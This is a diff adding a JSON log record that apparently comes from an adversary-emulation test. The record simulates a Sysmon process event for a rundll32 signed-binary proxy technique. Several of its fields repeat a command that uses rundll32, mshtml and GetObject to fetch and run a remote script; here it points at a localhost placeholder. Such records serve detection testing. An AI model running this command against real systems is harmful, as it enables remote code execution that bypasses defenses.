@@ -1,0 +1,23 @@
+[
+  {
+    "timestamp": "2026-12-05T22:27:55.498609",
+    "technique_id": "T1218.011",
+    "technique_name": "Signed Binary Proxy Execution: Rundll32",
+    "test_name": "Rundll32 execute JavaScript Remote Payload With GetObject",
+    "execution_type": "native",
+    "event_id": 1,
+    "log_channel": "Microsoft-Windows-Sysmon/Operational",
+    "provider": "Microsoft-Windows-Sysmon/Operational",
+    "record_id": 1,
+    "time_created": "2026-12-05 22:27:55",
+    "payload": "Native Execution Test: T1218.011 - Rundll32 execute JavaScript Remote Payload With GetObject\nRaw TTPnt Command  : rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:#{file_url}\").Exec();window.close();\nExecuted Command : rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:http://127.0.0.1/ttpnt_safe_offline\").Exec();window.close();\nStdOut           : ",
+    "image_path": "C:\\Windows\\System32\\rundll32.exe",
+    "command_line": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:http://127.0.0.1/ttpnt_safe_offline\").Exec();window.close();",
+    "parent_image": "C:\\Windows\\System32\\rundll32.exe",
+    "ParentImage": "C:\\Windows\\System32\\rundll32.exe",
+    "target_object": "",
+    "TargetObject": "",
+    "native_test_command": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:#{file_url}\").Exec();window.close();",
+    "executed_command": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:http://127.0.0.1/ttpnt_safe_offline\").Exec();window.close();"
+  }
+]
